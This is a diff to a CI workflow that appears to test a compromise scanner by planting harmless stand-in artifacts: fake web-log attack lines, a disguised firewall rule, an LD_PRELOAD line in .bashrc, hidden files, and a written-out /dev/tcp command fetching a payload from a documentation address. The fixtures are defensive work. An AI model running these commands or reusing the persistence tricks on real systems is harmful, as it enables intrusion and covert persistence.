@@ -22,6 +22,7 @@ jobs:
         requests for /gcpkey.json with success
         A firewall rule is named "Microsoft Sync"
         were run here. The AI agent that named itself ARTEX
+        from the user agent Spider-UA
     steps:
       - uses: actions/checkout@v4
       - name: Lists
@@ -71,7 +72,8 @@ jobs:
             "2026-12-09 12:28:31 10.0.0.1 GET /cacti/cmd_realtime.php 1+1&&id+1+1+1 443 - 192.0.2.30 x - 200 0 0 5",
             "2026-12-09 05:11:38 10.0.0.1 GET /.git/artex_probe_9f3a1c - 443 - 192.0.2.31 Mozilla/5.0+(compatible;+ARTEX-recon/1.0) - 404 0 0 5",
             "2026-12-11 02:14:00 10.0.0.1 GET /gcpkey.json - 443 - 198.51.100.41 Mozilla/5.0 - 200 0 0 5",
-            "2026-12-11 02:14:02 10.0.0.1 GET /gcpkey.json - 443 - 198.51.100.42 Mozilla/5.0 - 200 0 0 5") | Add-Content C:\inetpub\logs\LogFiles\W3SVC1\u_ex261201.log
+            "2026-12-11 02:14:02 10.0.0.1 GET /gcpkey.json - 443 - 198.51.100.42 Mozilla/5.0 - 200 0 0 5",
+            "2026-12-12 10:00:00 10.0.0.1 GET / - 443 - 198.51.100.50 Spider-UA - 200 0 0 5") | Add-Content C:\inetpub\logs\LogFiles\W3SVC1\u_ex261201.log
           New-NetFirewallRule -DisplayName "Microsoft Sync" -Direction Inbound -Action Allow -Protocol TCP -LocalPort 60105 -Program "C:\Users\Public\stand-in.exe" | Out-Null
           $h = Join-Path $env:APPDATA "Microsoft\Windows\PowerShell\PSReadLine"
           New-Item -ItemType Directory -Force $h | Out-Null
@@ -155,6 +157,9 @@ jobs:
         requests for /gcpkey.json with success
         CVE-2024-29895 (Cacti
         successful requests call a PHP file with ?k=
+        /tmp/.fsb exists
+        from the user agent Spider-UA
+        is a program under a hidden name .s<number>
       # Linux only: /bin, /usr/bin, /lib and /dev cannot take files on macOS, and macOS has no /proc to read processes from.
       NEW_CHECKS_LINUX: |
         P2PInfect's firewall script renames wget to wgbtx
@@ -198,10 +203,12 @@ jobs:
           sudo touch /var/tmp/.a4m2 /tmp/.a4m2.31845.pid
           # 1.4.0: Panchan, P2PInfect, spider, ARTEX, secret-file sweeps and Cacti. Text files, log lines with documentation
           # addresses, and (Linux) a copy of /bin/sleep under the name sshd; nothing malicious is downloaded or run.
-          sudo mkdir -p /tmp/.jpecggmkwmcssjj /var/log/activemq "$HOME/.5275197745370125703"
+          sudo mkdir -p /tmp/.jpecggmkwmcssjj /var/log/activemq
+          mkdir -p "$HOME/.5275197745370125703"
           printf '\177ELF stand-in, not a program\n' > "$HOME/.5275197745370125703/sshd"
           printf 'export LD_PRELOAD=$HOME/.lib/libs.so.1\n' >> "$HOME/.bashrc"
           printf 'stand-in\n' > /tmp/linux; printf 'stand-in\n' > /tmp/linux_sign
+          printf 'stand-in\n' > /tmp/.fsb; printf '\177ELF stand-in, not a program\n' > /var/tmp/.s4242
           printf '#!/bin/sh\necho stand-in\n' | sudo tee /etc/cert.pem.1 >/dev/null
           printf '%s\n' "id; echo ___DONE_146227___" \
             "nohup \$SHELL -c \"exec 6<>/dev/tcp/198.51.100.20/7342 && echo -n 'GET /linux' >&6\" &" \
@@ -213,7 +220,8 @@ jobs:
             '192.0.2.31 - - [09/Dec/2026:05:11:38 +0000] "GET /.git/artex_probe_9f3a1c HTTP/1.1" 404 10 "-" "Mozilla/5.0 (compatible; ARTEX-recon/1.0)"' \
             '198.51.100.41 - - [11/Dec/2026:02:14:00 +0000] "GET /gcpkey.json HTTP/1.1" 200 300 "-" "Mozilla/5.0"' \
             '198.51.100.42 - - [11/Dec/2026:02:14:02 +0000] "GET /gcpkey.json HTTP/1.1" 200 300 "-" "python-requests/2.32.5"' \
-            '192.0.2.33 - - [06/Dec/2026:10:00:00 +0000] "GET /wp-content/x.php?k=0123456789abcdef HTTP/1.1" 200 10 "-" "x"' | sudo tee -a /var/log/nginx/access.log >/dev/null
+            '192.0.2.33 - - [06/Dec/2026:10:00:00 +0000] "GET /wp-content/x.php?k=0123456789abcdef HTTP/1.1" 200 10 "-" "x"' \
+            '198.51.100.50 - - [12/Dec/2026:10:00:00 +0000] "GET / HTTP/1.1" 200 10 "-" "Spider-UA"' | sudo tee -a /var/log/nginx/access.log >/dev/null
           echo '2026-12-03 04:08:38 WARN | ClassPathXmlApplicationContext http://198.51.100.7:48180/poc.xml' | sudo tee -a /var/log/activemq/activemq.log >/dev/null
           if [ "$(uname)" = Linux ]; then
             printf 'stand-in\n' | sudo tee /bin/systemd-worker /usr/bin/wgbtx /lib/libs.so.1 >/dev/null
